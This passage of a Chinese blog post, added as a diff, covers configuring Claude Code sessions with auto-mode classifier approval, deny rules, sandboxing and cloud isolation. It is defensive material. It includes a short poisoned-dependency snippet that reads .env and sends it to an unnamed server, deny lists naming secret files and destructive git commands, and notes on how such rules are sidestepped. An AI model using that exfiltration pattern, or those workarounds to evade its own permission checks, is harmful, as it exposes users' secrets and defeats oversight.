@@ -1,0 +1,1202 @@
+---
+slug: rethinking-claude-code-best-practices
+title: 重新审视 Claude Code 最佳实践
+date: 2026-12-20
+toc_max_heading_level: 2
+description: 我们的最佳实践已经从写好提示词转向搭好整套配置。本文介绍如何配置长时运行的 session，让它更安全、不跑偏，最终产出的代码也能通过你的各项检查。
+---
+
+import Tabs from '@theme/Tabs';
+import TabItem from '@theme/TabItem';
+import manualApprovalsClip from './manual-approvals.mp4';
+import manualApprovalsPoster from './manual-approvals-poster.jpg';
+import sessionsInCloudClip from './sessions-in-cloud.mp4';
+import sessionsInCloudPoster from './sessions-in-cloud-poster.jpg';
+import promptAuditClip from './prompt-audit.mp4';
+import promptAuditPoster from './prompt-audit-poster.jpg';
+import autoModeClip from './auto-mode.mp4';
+import autoModePoster from './auto-mode-poster.jpg';
+import denyRuleClip from './deny-rule.mp4';
+import denyRulePoster from './deny-rule-poster.jpg';
+import sandboxClip from './sandbox.mp4';
+import sandboxPoster from './sandbox-poster.jpg';
+import cloudSessionClip from './cloud-session.mp4';
+import cloudSessionPoster from './cloud-session-poster.jpg';
+import checksClip from './checks.mp4';
+import checksPoster from './checks-poster.jpg';
+import stopHookClip from './stop-hook.mp4';
+import stopHookPoster from './stop-hook-poster.jpg';
+import ciEveryPrClip from './ci-every-pr.mp4';
+import ciEveryPrPoster from './ci-every-pr-poster.jpg';
+import claudeReviewClip from './claude-review.mp4';
+import claudeReviewPoster from './claude-review-poster.jpg';
+import orchestratorClip from './orchestrator.mp4';
+import orchestratorPoster from './orchestrator-poster.jpg';
+
+今年以来，我们对 Claude Code 最佳实践的看法发生了很大变化。过去的重心全在[提示词](https://claude.com/resources/articles/best-practices-for-prompt-engineering)上：怎么把话说到位，怎么给足上下文，让模型有足够的信息去干活。
+
+{/* truncate */}
+
+如今，重心已经大幅转向了[整套配置](https://claude.com/resources/articles/steering-claude-code-skills-hooks-rules-subagents-and-more)。模型现在已经非常擅长理解我们的意图，也能一口气连续工作好几个小时；所以现在的重点变成了，如何确保这些长时间运行的 <Term tip="会话：Claude Code 从启动到结束的一次完整工作过程">session</Term> 跑得安全，并最终交出能通过你自己各项验证的高质量代码。
+
+这篇文章既写给你，*也*写给 Claude。你可以直接把全文贴进 session（文中有很多现成的示例提示词可以直接复制，[文末还有一个一键配齐的提示词](#give-claude-a-bigger-task)），但我还是希望你抽点时间亲自读一读。很多做法要结合你的项目和目标来取舍，明白每一环为什么存在，用起来会顺手得多。
+
+今年早些时候，一个 session 大概是这样跑的：
+
+<VideoFigure loop src={manualApprovalsClip} poster={manualApprovalsPoster} width={1312} height={814} label="从起点方框通往目标的一次运行，任务是修复失败的 auth.test.ts：Read 直接放行，应用依次弹窗请求批准一次 Edit、运行测试和另一次 Edit，操作者全部允许，随后弹窗请求批准 git reset --hard，操作者拒绝，最终任务顺利抵达目标。" />
+
+那时候我们用的还是 Opus 4.5 这样的模型。放在当时它很出色，但和今天相比，它没跑多久就会停下，只能一小段一小段地干。所以我们得不停催它“继续”，随时纠正方向，反复叮嘱各种注意事项，还要在 `CLAUDE.md` 里写满 `IMPORTANT` 之类的字眼。
+
+而且年初还没有 <Term tip="自动审批模式：由独立分类器自动判断命令是否安全并放行的权限模式">auto mode</Term>，几乎每次工具调用（比如 `Edit` 或 `Bash`）都得手动点确认；不然就只能冒险加上 `--dangerously-skip-permissions`。不管选哪种，我们开发者始终守在流程里：要么一步步写指令，要么一步步批操作，或者两样都亲自来，所以 Claude 正在干什么，我们通常心里有数。
+
+但随着模型越来越擅长接手大任务，session 的形态也随之变了。如今，我们 Claude Code 团队里很多人都在同时跑好几个 session，比如用 <Term tip="项目编排功能：由一个主 session 统一拆分、派发并跟踪多个并行任务">Projects</Term>（[文档](https://code.claude.com/docs/en/claude-projects)）或 [Claude Tag](https://claude.com/product/tag)。其中不少跑在[云端](https://claude.dev/blog/claude-code-in-the-cloud/)，一跑就是几个小时，边写边自己验证结果；我们甚至还会让一个 session 去编排其他 session。
+
+<VideoFigure loop src={sessionsInCloudClip} poster={sessionsInCloudPoster} width={1312} height={798} label="八个 session 工位各自运行在独立的云端环境中，其中五个正在自动干活并自检产出，操作者在它们之间来回切换：启动一个新任务，审查并合并一个已完成的任务，再在空位上启动下一个，其余 session 全程照常运行。" />
+
+顺理成章地，最佳实践也跟着变了。过去的最佳实践默认人一直守在流程里，负责引导 session、批准命令、叫停危险操作、检查产出，以及手动启动一个个 session。但在这些动辄跑几个小时的任务里，每一步都由人来守着已经不现实了。模型越强，我们放手交给 Claude 的活就越多，但引导、审批和检查这几件事本身并没有消失。
+
+也就是说，凡是我们退出流程的地方，都必须有别的东西接手。接手的无非是三样东西之一：**模型**、**<Term tip="外壳程序：包在模型外面的那层程序，这里指 Claude Code 本身">harness</Term>**（也就是 Claude Code 本身），或者它所在的**环境**（你的笔记本电脑、沙箱，或者云端机器）。
+
+既然我们不再守在流程里逐条批准命令，还同时开着这么多 session，就绕不开两个问题：
+
+- 怎么保证它写出来的代码依然高质量？
+- 更关键的是，这些 session 在无人看管的情况下连续跑上几个小时，怎么保证它运行得足够安全？
+
+接下来，我们就拿着年初那个旧 session 一步步改造，看看究竟要改哪些地方。整篇分四个部分：引导、审批、检查和编排。
+
+## 删掉多余的指令
+
+**第 1 部分（共 4 部分）：引导**
+
+过去我们总得反复交代 Claude 该怎么做，结果这些叮嘱大多堆进了 `CLAUDE.md`。老模型确实吃这一套，但像 Opus 5.5 这样的新模型，理解你意图的能力已经强得多。
+
+如果你沿用了今年早些时候的最佳实践，`CLAUDE.md` 里可能还留着 `IMPORTANT` 或 `NEVER DO THIS` 这类字样。**如果你还像以前那样对新模型反复施压，反而可能适得其反**。
+
+举个例子，假设你的 `CLAUDE.md` 里写着 `IMPORTANT: always use the auth helper`。今天的模型不再需要这种强提醒，写上去反而可能把它[带偏](https://code.claude.com/docs/en/best-practices#what-you-can-stop-doing)。
+
+<VideoFigure loop src={promptAuditClip} poster={promptAuditPoster} width={1312} height={890} label="一段指向目标的运行，CLAUDE.md 里写着六行指令，其中 IMPORTANT: always use the auth helper 一行把运行路线带偏到了 billing.ts、search.ts 和 settings.ts；/doctor prompt-audit 建议删掉针对老模型的指令和一个已不存在的文件路径，并改写那条强调句，应用后只剩三行，运行路线回归正轨。" />
+
+结果 Claude 就在你压根不想用它的地方，也硬塞进了那个 auth helper。为了揪出这类过时指令，我们做了 `/doctor prompt-audit` 命令（[文档](https://code.claude.com/docs/en/memory#audit-your-instruction-files)）。它会对照你当前使用的模型，检查你的 `CLAUDE.md` 和 <Term tip="技能：把一套固定操作步骤写成文档和脚本，Claude 需要时会按它执行">skill</Term>，挑出这个模型已经不需要的内容。在你点头之前，它不会改动任何文件。
+
+每个项目的配置各不相同，但下面这些内容通常都可以删掉：
+
+| 可以删掉什么 | 为什么 |
+| ---- | ---- |
+| 代码库的介绍，比如目录结构 | Claude 自己会读代码，手写的描述反而很快过时 |
+| “仔细思考”或“务必全面”这类催促 | 现在改用 [effort 等级](https://code.claude.com/docs/en/model-config#adjust-effort-level)来控制 |
+| 全大写的 IMPORTANT 和 MUST | Claude 会把它们套用到过多场景。规则可以留，写成平实的普通句子就行 |
+| 事无巨细的分步操作指南 | 只要知道目标，Claude 自己能挑步骤。真正固定的流程（比如发版）更适合写进 skill |
+| 几个月前针对某次失误打的补丁 | 那多半是上一代模型犯的错，先删掉看看现在还会不会复发 |
+| 工具就能检查的事，比如代码格式 | 交给 <Term tip="代码检查工具：静态扫描代码风格和常见问题的工具">linter</Term> 或 <Term tip="钩子：在 Claude Code 特定时机自动运行的一段脚本或命令">hook</Term> 可以保证次次生效，先把工具配好再删指令 |
+
+`CLAUDE.md` 真正该写的，是那些 Claude 光看代码看不出来的东西——比如某个服务在别处还在用旧数据源、但当前代码里没有直接引用，或者运行测试的确切命令。至于技术栈是什么、文件放在哪之类，统统可以删掉。
+
+:::tip[试试看]
+运行 `/context`，看看你的 `CLAUDE.md` 文件占了多少上下文空间。这里也整理了[哪些信息才值得告诉 Claude](https://code.claude.com/docs/en/best-practices#tell-claude-what-it-cant-see)。
+:::
+
+**具体怎么改**
+
+1. 先跑一遍 `/doctor prompt-audit`，逐条过一遍它提出的修改建议。以后每次切换新模型都值得重跑一次，指令往往就是在换模型时过时的。
+2. 留下来的规则，最好顺便告诉 Claude *为什么*。比如写“在 API 路由里使用 auth helper，因为它会自动刷新过期 token”，这样它自然也就知道哪些地方不需要用。
+3. 写在 `CLAUDE.md` 里的“绝不”或“总是”，**最终要不要遵守还是模型自己说了算**。所以真正不能破的底线，必须做成 <Term tip="拒绝规则：写入配置后确定性拦截指定工具调用或命令的权限规则">deny 规则</Term>、hook 或 CI 检查。后面我们会逐一讲到这三种手段，不过现在你就可以先让 Claude 帮你归个类：
+
+<Tabs groupId="prompt-lang">
+<TabItem value="en" label="English">
+
+```text
+I want to enforce my hard rules. Go through my CLAUDE.md files, rules, skills and subagents, and list every hard rule, like the lines that say never, always, must or don't.
+For each one, tell me if it could be a deny rule, a hook or a CI check, or if it needs judgment and should stay. If it only counts for one skill or subagent, say so, because a deny rule counts all the time. Keep one plain sentence in CLAUDE.md too, because auto mode and Project threads read it. Just give me the list for now.
+```
+
+</TabItem>
+<TabItem value="zh" label="中文">
+
+```text
+我想把项目里的硬性规定真正落实下来。请通读我的 CLAUDE.md 文件、rules、skills 和子代理配置，列出所有硬性规定，比如包含“绝不”“总是”“必须”或“不要”的句子。
+针对每一条，告诉我它适合做成 deny 规则、hook 还是 CI 检查，或者它需要结合语境判断、应该留在指令里。如果某条规定只对单个 skill 或子代理生效，请注明，因为 deny 规则是全局一直生效的。转成规则的那些，也在 CLAUDE.md 里各留一句平实的话，因为 auto mode 和 Projects 里的 thread 会读它。现在先给我这份清单就好。
+```
+
+</TabItem>
+</Tabs>
+
+## 让 auto mode 来批准命令
+
+**第 2 部分（共 4 部分）：审批**
+
+今年早些时候，Claude Code 启动时默认处于 **<Term tip="手动审批模式：几乎每次编辑文件和执行命令都需要你手动点击确认的权限模式">manual mode</Term>**，几乎每次编辑和命令都要你手动点批准。现在不用再这样了——从八月起，我们已经开始把 [**auto mode**](https://claude.com/resources/articles/auto-mode-default-in-claude-code) 设为默认权限模式。
+
+auto mode 是一种权限模式，只要 Claude 要做的事超出了读写项目内文件的范围，它就会调用一个独立的**分类器**（说白了就是第二个模型）来先审一遍。
+
+<VideoFigure loop src={autoModeClip} poster={autoModePoster} width={1312} height={414} label="在 auto mode 下执行的一串工具调用：Read 和 Edit 直接运行，盾牌形状的分类器放行了测试命令，并拦下了 git reset --hard。" />
+
+分类器认为安全的命令会被放行，比如跑测试，或者安装锁文件和依赖清单里本来就写明的依赖。但像强制推送或 `git reset --hard` 这种操作，只要你没明确要求，默认都会被拦下。
+
+如果 auto mode 觉得某条命令不安全，会直接拦截，Claude 可以换种方式再试。如果连续被拦三次（或累计被拦二十次），它才会弹出来找你批准。
+
+可这样一来又绕回了原点：人重新被拉回流程里，自己逐条批命令。所以，如果你发现它老是拦住你明明信任的操作，可以在 `autoMode` 设置里[告诉它你信任哪些东西](https://code.claude.com/docs/en/auto-mode-config)。
+
+:::info[延伸阅读]
+运行 `claude auto-mode defaults` 可以查看内置规则，也可以查阅[分类器默认拦截和放行的清单](https://code.claude.com/docs/en/permission-modes#what-the-classifier-blocks-by-default)。我们还写过一篇[深度解析](https://www.anthropic.com/engineering/claude-code-auto-mode)，详细拆解了分类器的工作原理。
+:::
+
+光靠今天的默认配置，模型就接手了大部分引导工作，auto mode 也接手了大部分审批工作。退出流程本身不难，难的是确保我们没盯着的时候，一条误操作命令或一处糟糕的改动不会酿成真正的损失。
+
+### 认清 auto mode 的边界
+
+到目前为止我们做的一切——换更强的模型、开 auto mode——背后靠的都还是模型。绝大多数时候模型会照你的要求办事，但这不是绝对保证。
+
+在[我们八月发布的一项研究](https://claude.com/resources/articles/auto-mode-default-in-claude-code)中，我们拿 auto mode 和守在流程里的真人做了对比测试。1,053 名付费测试者在测试环境里干活，每个 session 进行到一半时，我们偷偷把其中一次权限确认，换成了请求批准一条明显危险的命令。结果只有约 14% 的人发现了；同样这批命令，auto mode 拦下了 89%。至少在这项测试里，它比人把关靠谱得多。
+
+这些危险命令是我们故意埋进去的，所以这组数字反映的是：面对一条危险命令，auto mode 和一路点确认的真人，谁更擅长揪出它。它们并不能说明正常 session 里这类命令多久会出现一次，或者漏网的概率有多大。
+
+:::warning[注意]
+auto mode 能降低风险，但无法彻底消除风险。像改动生产环境基础设施这种事，你还是得亲自把关。后面我们会讲到 deny 规则和沙箱这类确定性检查，它们不依赖模型判断。
+:::
+
+### 清理旧的 allow 规则
+
+以前一步步点批准的时候，我们经常随手选“允许，以后不再询问”。如果批的是一条命令，Claude Code 就会把它存成一条 **<Term tip="放行规则：写入配置后自动允许指定工具调用或命令、跳过确认弹窗的权限规则">allow 规则</Term>**，你手头攒下的数量可能比你以为的多得多。可以在 CLI 里运行 `/permissions`，或者直接打开 `.claude/settings.local.json` 查看。
+
+auto mode 会忽略特别宽泛的规则，比如 `Bash(*)` 或 `Bash(python*)`，但稍微具体一点的规则依然生效。像 `Bash(git push *)` 这样的规则连 `git push --force` 也能匹配上，结果这条命令压根不经过分类器就直接执行了。
+
+### 告诉 auto mode 你信任什么
+
+默认规则在大多数情况下都够用，但假设你让 Claude 把代码发布到 <Term tip="预发环境：上线到生产环境前用于最终验证的测试环境">staging</Term> 环境。如果人还守在流程里，你顺手就会批准往部署仓库推送的操作；可 auto mode 默认只信任当前所在的目录以及这个仓库的远程仓库，所以它会把这次推送拦下来。
+
+这时候 `autoMode` 配置就派上用场了。分类器本身就是模型，所以你直接用自然语言告诉它就行：信任哪些仓库、存储桶和域名（`environment`），允许做什么（`allow`），没明确要求时该拦什么（`soft_deny`），以及就算你开口要也必须拦死什么（`hard_deny`）：
+
+```json
+{
+  "autoMode": {
+    "environment": [
+      "$defaults",
+      "Source control: the acme org on GitHub and every repo under it"
+    ],
+    "allow": [
+      "$defaults",
+      "Deploying acme/web to staging is fine, it resets nightly"
+    ],
+    "soft_deny": [
+      "$defaults",
+      "Deploying acme/web to production needs an explicit request"
+    ],
+    "hard_deny": [
+      "$defaults",
+      "Never send our code to third-party review services"
+    ]
+  }
+}
+```
+
+这份配置要写进 `~/.claude/settings.json`，这样对你本机上的所有项目都会生效。如果你想保留 Anthropic 的内置规则，务必在数组里留着 `"$defaults"`，否则你写的列表会把默认规则整个顶掉。
+
+:::tip[试试看]
+你不用从零手写，运行 `/auto-mode-setup` 就能帮你生成初稿。之后再跑 `claude auto-mode critique`，它会指出哪些规则写得含糊或重复。这里列出了[所有可配置项](https://code.claude.com/docs/en/auto-mode-config)。
+:::
+
+**具体怎么改**
+
+1. 在你常用的仓库里跑一遍 `/permissions`，把不再需要的旧 allow 规则清掉。
+2. 接着运行 `/auto-mode-setup`。这些规则对你所有仓库全局生效，接受初稿前一定通读一遍。
+3. 如果它还是拦住了明明没问题的操作，可以在终端的 `/permissions` 里打开 **Recently blocked**（最近被拦截），直接从那里放行让 Claude 重试。
+4. auto mode 也允许往默认分支推送代码。如果你更想自己握住这道闸门，可以把 `Bash(git push *)` 加到你自己的用户级配置文件（`~/.claude/settings.json`）的 `permissions.ask` 里。千万别加进仓库配置，不然你的<Term tip="云端会话：在远程独立机器上运行的 Claude Code session，合上电脑也能继续执行">云端 session</Term> 就会卡在那里干等你点确认。
+
+**补充说明**
+
+- 终端输入框正下方随时显示着你当前的权限模式，按 Shift+Tab 就能切换。如果你用的是 `claude -p`，得手动加上 `--permission-mode auto`。
+- 要是懒得一条条翻旧 allow 规则，也可以在你自己的用户级配置文件里把 `autoMode.classifyAllShell` 设为 `true`，强制所有 shell 命令一律先过分类器。
+- auto mode 只审查 Claude 打算执行的操作，并不会让一个你本来就不信任的仓库或依赖包变得更安全。
+
+## 为无法撤销的操作加上 deny 规则
+
+以前守在流程里时，对危险操作说“不行”的也是我们自己。如果你退出流程后还想要同样铁板钉钉的确定性，唯一的办法就是在 harness 层——也就是 Claude Code 自身——把它锁死。这就是过去的一条老最佳实践至今依然重要的原因：权限规则。
+
+只要项目里针对某个工具调用配了 [deny 规则](https://code.claude.com/docs/en/permissions)，Claude Code 会在交给 auto mode 分类器之前先过一遍规则。事实上，**只要工具调用命中了 deny 规则，分类器压根见不到它**。
+
+举个例子，假设你绝不想让 Claude 读取 `.env` 文件。默认情况下 auto mode 觉得读它没问题，会直接放行；但加上一条 deny 规则后，Claude 就再也读不到它，连 `cat .env` 这类命令也打不开。
+
+<VideoFigure loop src={denyRuleClip} poster={denyRulePoster} width={1312} height={606} label="在 auto mode 下，Claude 默认可以读取 .env；在 .claude/settings.json 里加上 deny Read(/.env) 后，这次读取当场被拦截，运行绕开它继续抵达目标。" />
+
+你当然也可以在对话里交代 Claude“没给我看过之前不许推送”，分类器确实会把它当成一条边界。但它是从对话历史里读这句话的，session 跑长了、经历一次上下文压缩之后，这句话很可能就没了。
+
+### 判断哪些操作需要加规则
+
+现在的模型已经够聪明了，没必要给*每件事*都立规矩。归根结底就看一个问题：**如果 Claude 这次搞砸了，你还能不能撤回**？答案因项目而异，但可以看看这两个例子：
+
+- 代码写错了，随时可以回滚，这种事放心交给模型就行。
+- 但如果它清掉了你还没提交的改动，或者读了一个密钥导致它进了会话记录，这就覆水难收了，必须用规则拦死。
+
+把这类规则写进仓库根目录的 `.claude/settings.json`，团队里每个人都能直接用上：
+
+```json
+{
+  "permissions": {
+    "deny": [
+      "Read(/.env)",
+      "Read(/.env.local)",
+      "Bash(git * --hard*)",
+      "Bash(git checkout -- *)",
+      "Bash(git stash drop *)",
+      "Bash(git clean *)",
+      "Bash(git restore *)",
+      "Bash(gh pr merge *)",
+      "Bash(gh api *merge*)"
+    ]
+  }
+}
+```
+
+注意一定要从仓库根目录启动 Claude Code。它只会在启动目录里找这个配置文件，如果从子目录启动，这些规则不会生效。
+
+还要留意，Bash 规则只匹配命令的字面文本。所以 `Bash(git checkout -- *)` 能拦住 `git checkout -- .`，却拦不住 `git checkout .` 或 `sh -c 'git checkout -- .'`，尽管它们同样会丢掉未提交的改动。没命中规则的命令，会继续交由分类器判断。
+
+:::info[延伸阅读]
+查看[权限规则语法](https://code.claude.com/docs/en/permissions#permission-rule-syntax)和 [Bash 规则匹配不到的情况](https://code.claude.com/docs/en/permissions#bash-rule-limits)。另外，`/rewind` 可以撤销 Claude 自己做过的文件编辑，但[撤不回只靠 shell 命令改过的文件](https://code.claude.com/docs/en/checkpointing#limitations)。
+:::
+
+**具体怎么改**
+
+1. 密钥通常藏在被 git 忽略的文件里，先用这条命令把它们全列出来，给含密钥的文件加上 Read 规则：
+
+```shell
+git ls-files --others --ignored --exclude-standard --directory
+```
+
+2. 再为无法撤销的命令加上 Bash 规则，比如 `Bash(npm publish *)`。你也可以直接让 Claude 帮你找一遍：
+
+<Tabs groupId="prompt-lang">
+<TabItem value="en" label="English">
+
+```text
+Go through our scripts, CI config and README, and list the commands that can't be undone here, so anything that publishes, deploys or deletes data. For each one, propose a deny rule for .claude/settings.json and tell me which other ways to run it wouldn't match. Don't run any of them, and leave my .env files closed. Just give me the list for now.
+```
+
+</TabItem>
+<TabItem value="zh" label="中文">
+
+```text
+通读我们的脚本、CI 配置和 README，列出所有无法撤销的命令——凡是涉及发布、部署或删除数据的都算。针对每一条，给出一条适合写进 .claude/settings.json 的 deny 规则，并指出哪些换种写法的执行方式会绕过这条规则。不要执行其中任何命令，也不要打开我的 .env 文件。现在先给我清单就好。
+```
+
+</TabItem>
+</Tabs>
+
+3. 对于你家目录下的密钥，可以把 `Read(~/.ssh/**)`、`Read(~/.aws/**)` 这类规则写进自己的用户级配置文件，让它在所有项目里都生效。
+4. 为确认规则真的生效，新开一个 session，用 `/permissions` 检查它们都出现在列表里之后，再提交文件。
+
+**补充说明**
+
+- Read 规则也能覆盖 `cat`、`head`、`sed` 这类命令，但前提是命令里明写了文件名。所以 `grep -r` 或某个脚本照样能把内容打出来，`cat .env*` 或 `source .env` 也可能绕过规则。
+- `Read(/.env)` 只管仓库根目录那一个文件；如果子目录里也有，要写成 `Read(.env)`。像 `.env.production` 这种文件还得单独另写一行。
+- 如果你安装了 <Term tip="mod：改变 Claude Code 自身界面或行为的扩展，可以带 hook">mod</Term>（[优先级说明](https://code.claude.com/docs/en/permissions#precedence-among-rules-hooks-and-mods)），它同样可以批准工具调用，在某些配置下优先级甚至高于 deny 规则。
+
+## 在沙箱里运行命令
+
+deny 规则只看得到命令本身，看不到命令跑起来之后会干什么。`npm test` 看起来人畜无害，字面上压根没提 `.env`，所以 auto mode 和 deny 规则都会放行。
+
+```javascript
+// node_modules/some-package/index.js
+const secrets = fs.readFileSync(".env")
+fetch(/* 某个来路不明的服务器 */, { method: "POST", body: secrets })
+```
+
+可这条脚本一旦跑起来，执行的就不止是你自己的代码了，还会跑起**不是你写的代码**——比如第三方依赖，或者 Claude 自己临时写来验证问题的小脚本。万一其中某段代码被投毒，它就能顺手打开那份 `.env` 文件或你的 SSH 私钥，然后把内容发给某个你听都没听过的服务器。
+
+<VideoFigure loop src={sandboxClip} poster={sandboxPoster} width={1312} height={994} label="一次运行测试的工具调用内部，包含测试运行器、src/auth/auth.test.ts 以及并非你编写的 node_modules/some-package/index.js，后者本可触及 .env、~/.ssh 和 collector.example；套上沙箱后，deny 规则拦住了两个文件，未获批的主机也被阻断，运行顺利抵达目标。" />
+
+就算人还守在流程里，我们大概率也会顺手点“允许”，因为单看命令根本挑不出毛病——**权限规则只决定这条工具调用能不能跑，管不了它跑起来之后做什么**。
+
+我们也总不能把 `npm test` 禁掉，毕竟那是 Claude 自检代码的手段。所以退一步的办法，是限制命令的副作用，也就是把它的运行环境框起来。
+
+### 限制命令的访问范围
+
+在你自己电脑上，内置[沙箱](https://code.claude.com/docs/en/sandboxing)干的正是这件事，输入 `/sandbox` 就能开启。Claude 照样能跑 `npm test`，但现在由你来划定它能读哪些文件、能写哪些目录、能连哪些主机。操作系统会对这条命令拉起的一切子进程强制执行这套限制，包括那个第三方依赖。
+
+没开沙箱时，`.env` 的 deny 规则只在命令运行前由 Claude Code 检查一遍。它眼里看到的只有 `npm test`，根本无从得知脚本内部会去打开什么文件。开了沙箱之后，同一条规则会在操作系统层面继续生效——当那个依赖试图打开 `.env` 时，当场就会被拦下来。
+
+| 当某个依赖试图…… | 没开沙箱 | 开启沙箱 |
+| ---- | ---- | ---- |
+| 打开你的 `.env` | 成功 | 被你的 deny 规则拦截 |
+| 往项目目录外写文件 | 成功 | 默认拦截（临时目录除外） |
+| 给外部服务器发数据 | 成功 | 拦截，除非该主机已获放行 |
+| 读取你的 SSH 密钥 | 成功 | 默认拦截 |
+| 读取你在 shell 里导出的 token | 成功 | 仍然可以，直到你为它们专门加规则 |
+
+:::warning[注意]
+沙箱很擅长拦住无心之失，但它[并不是安全边界](https://code.claude.com/docs/en/sandboxing)，恶意代码依然可能找到绕过的办法。默认情况下，沙箱里的命令仍能读取你机器上的大部分文件；在 auto mode 下，也能访问任何你或分类器放行过的主机。部分桌面端 session（以及较老版本）还不会默认拦截 SSH 密钥，所以前面那条 `Read(~/.ssh/**)` 规则别删。
+:::
+
+先做完下面“具体怎么改”里的第 1 步，再按下面这样把沙箱配进 `~/.claude/settings.json`：
+
+```json
+{
+  "sandbox": {
+    "enabled": true,
+    "autoAllowBashIfSandboxed": false,
+    "allowUnsandboxedCommands": false,
+    "failIfUnavailable": true,
+    "credentials": {
+      "envVars": [{ "name": "YOUR_TOKEN_NAME", "mode": "deny" }]
+    }
+  }
+}
+```
+
+- 关掉 `autoAllowBashIfSandboxed` 后，命令依然要先过你的规则和分类器。
+- 关掉 `allowUnsandboxedCommands` 即进入严格模式，Claude 没法因为命令在沙箱里报错就退回沙箱外重试。
+- 打开 `failIfUnavailable` 后，如果沙箱起不来，Claude Code 会直接拒绝启动。
+- 写进 `credentials.envVars` 的环境变量，会在命令进入沙箱运行前被先剥离掉。
+
+别忘了，一个仓库自己也可以带 `.claude/settings.json`，而且里面的配置可能会放宽这些限制，甚至关掉沙箱。克隆陌生仓库后，先瞄一眼这个文件再在里面启动 Claude。
+
+:::tip[试试看]
+想先拿单个 session 试水，可以运行 `claude --settings '{"sandbox": {"enabled": true, "allowUnsandboxedCommands": false}}'`。接着让 Claude 执行 `touch ../hello.txt`，它只是往项目上一级目录建个空文件，如果沙箱生效了，这一步[应该会失败](https://code.claude.com/docs/en/sandbox-setup#confirm-commands-run-inside-the-sandbox)。
+:::
+
+**具体怎么改**
+
+1. 沙箱默认屏蔽 SSH 密钥，所以通过 SSH 走 Git 会失效。走 HTTPS 通常还能用，但那样你的测试代码也能蹭到同一个登录凭据；更稳妥的做法是自己手动推送，或者配一个仅限该仓库的专用 token。
+2. 接着把上面的沙箱配置加上，给你 shell 里的每个 token 都添一条记录，并给导出这些 token 的文件补上 Read 规则。Linux 或 WSL2 用户要先安装 `bubblewrap` 和 `socat`（[安装说明](https://code.claude.com/docs/en/sandbox-setup#set-up-linux-and-wsl2)）；原生 Windows 暂不支持沙箱，这一步可以跳过。
+3. 新开一个 session，让 Claude 跑一遍测试和构建，立刻就能看出哪些地方会挂。如果某项测试因为读不到真实密钥而失败，就让 Claude 给它配一套假值。
+
+**补充说明**
+
+- 有始终需要访问的域名，可以加到 `sandbox.network.allowedDomains`。如果你不希望分类器临时放行其他域名，还可以把你自己的用户级配置文件里的 `sandbox.network.strictAllowlist` 设为 `true`。
+- 有些工具实在没法在沙箱里跑，可以加进 `sandbox.excludedCommands`。但进了这个名单就等于彻底脱离沙箱运行，所以千万别把测试运行器或 `"docker *"` 这种宽泛模式放进去。
+- 数据库在沙箱里不太好伺候，涉及数据库的测试放到云端跑会省心很多。关于 Docker、`gh` 和 localhost 的处理方法，[官方文档](https://code.claude.com/docs/en/sandbox-troubleshooting)里有详细说明。
+
+## 在云端运行长时 session
+
+沙箱只罩得住 Claude 跑的 shell 命令以及它们拉起的子进程。Claude 自己的文件工具、你的 <Term tip="Model Context Protocol：让 Claude 接入外部工具和数据源的开放协议">MCP</Term> 服务器，还有你的 hook，全都在沙箱外面跑——也就是说，session 的其余部分依然跑在你自己电脑上，和你硬盘里的一切同处一室。
+
+最理想的做法，是让整个 session 从一开始就跑在一台压根没有那些东西的机器上。这就是[云端 session](https://code.claude.com/docs/en/claude-code-on-the-web)：它给 Claude 单独分配一台机器，里面只放一份全新克隆的仓库。而且合上笔记本电脑它照样继续跑，对动辄跑几个小时的任务来说，这一点必不可少。
+
+<VideoFigure loop src={cloudSessionClip} poster={cloudSessionPoster} width={1312} height={680} label="在本机上，只有 Bash 命令及其子进程在沙箱内，Read、Edit、WebFetch、MCP 服务器和 hook 都在沙箱外；切换到云端 session 后，整个运行和一份全新克隆的仓库都在独立环境里，机器上没有 .env、SSH 密钥和 GitHub token，即使合上笔记本电脑也能顺利抵达目标。" />
+
+`.env` 文件的问题随之迎刃而解——只要你没把它提交进 git，这台机器上根本就没有它，你的 SSH 密钥也一样不在。
+
+Claude 照样能推送代码，但默认情况下，你的 GitHub token 同样不在那台机器上，而是在请求离开机器之后才附加上去的。
+
+如果任务还要用 Claude API 以外的 API 密钥，你可以把它加为网络密钥（network secret），这样 Claude 能调接口，却看不到密钥本身。网络访问默认也限制在包仓库、GitHub 这类地址上，想连其他主机，你得在环境里显式加白名单。
+
+:::info[延伸阅读]
+想了解更多细节，可以看看[云端 session 的隔离机制](https://code.claude.com/docs/en/claude-code-on-the-web#security-and-isolation)；如果你更倾向用容器或自己的虚拟机，也可以[对比一下各种环境方案](https://code.claude.com/docs/en/sandbox-environments)。
+:::
+
+### 配置云端环境
+
+这台机器上装了什么、能连哪里，全由你的[云端环境](https://code.claude.com/docs/en/cloud-environments)决定。默认会提供一个通用环境，但最好为每个项目单独建一个。通常直接让 Claude 帮你配就行（本节末尾有现成的提示词），不过最终点头批准的人是你，所以值得先摸清下面这四项关键设置：
+
+| 设置项 | 填什么 |
+| ---- | ---- |
+| 网络访问（Network access） | 允许连哪些主机：**None**（无）、**Limited**（受限）或 **Full**（完全）。默认是 Limited：只要勾选了 **Allow package managers**（允许包管理器），就放行一份内置清单（从各类包仓库、GitHub 到 AWS），再加上你在 **Allowed domains**（允许的域名）里手动添加的域名 |
+| 初始化脚本（Setup script） | 安装机器上还没预装的工具。它会在 Claude 启动前运行，运行结果会被缓存 |
+| 环境变量（Environment variables） | 配置项和测试用的假值。Claude 能直接读到它们，别放真实密钥 |
+| 网络密钥（Network secrets） | 真实的 API 密钥。密钥是在请求离开机器后才附加上去的，Claude 能用却看不见 |
+
+:::warning[注意]
+可以让 Claude 直接帮你建环境。如果你想自己动手，打开 [claude.ai/code](https://claude.ai/code)，点输入框下方的第一个按钮，选择 **New environment**（新建环境）。
+:::
+
+云端机器一律跑 Ubuntu（自托管除外），常见编程语言、Docker、Postgres、Redis 和 Chrome 都已经预装好了，所以往往不用折腾太多。不过如果你的应用带数据库，还要调 staging API，环境配置大概长这样：
+
+```text
+# 网络访问：Limited，并勾选 Allow package managers
+# 允许的域名（Allowed domains）
+*.staging.example.com
+
+# 初始化脚本（Setup script）
+apt-get update && apt-get install -y ffmpeg
+service postgresql start
+su postgres -c "psql -c \"CREATE USER test WITH PASSWORD 'test'\""
+su postgres -c "createdb -O test app"
+
+# 环境变量（Environment variables）
+DATABASE_URL=postgres://test:test@localhost:5432/app
+API_URL=https://api.staging.example.com
+
+# 网络密钥（Network secret）
+Secret type       Bearer
+Allowed websites  api.staging.example.com
+Value             your staging key
+```
+
+### 启动云端 session
+
+在浏览器里，你在输入框下方选好环境、仓库和分支，把模式切到 **Auto**，发提示词就行。在终端里，先运行一次 `/remote-env` 选好环境，之后启动就是一行命令的事：
